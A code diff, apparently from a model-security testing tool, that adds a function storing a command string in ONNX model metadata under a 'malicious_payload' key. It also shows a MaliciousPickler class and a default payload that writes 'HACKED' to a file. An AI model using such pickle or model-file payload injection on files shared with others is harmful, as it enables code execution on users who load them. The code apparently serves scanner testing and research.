@@ -13,6 +13,8 @@ import pickle
 import struct
 from typing import Any, BinaryIO
 
+from onnx import StringStringEntryProto, ModelProto
+
 
 class Payload:
     DEFAULT_EXPLOIT = "with open('exploit.txt', 'w') as f:\n\tf.write('HACKED')"
@@ -72,3 +74,18 @@ class MaliciousPickler(pickle._Pickler):
         self.save(obj)  # save the original model
         self.write(pickle.STOP)  # add stop flag
         self.framer.end_framing()  # end of frame
+
+
+def onnx_load_malicious_payload(onnx_model: ModelProto, cmd: str = Payload.DEFAULT_EXPLOIT) -> None:
+    """
+    Load a payload into an onnx model
+
+    :param onnx_model: Onnx model to load payload into
+    :param cmd: Optional custom payload command to execute
+    """
+    # Create a new metadata property (key-value pair)
+    metadata = onnx_model.metadata_props
+    action_key = StringStringEntryProto()
+    action_key.key = "malicious_payload"  # clearly marking as malicious
+    action_key.value = cmd
+    metadata.append(action_key)
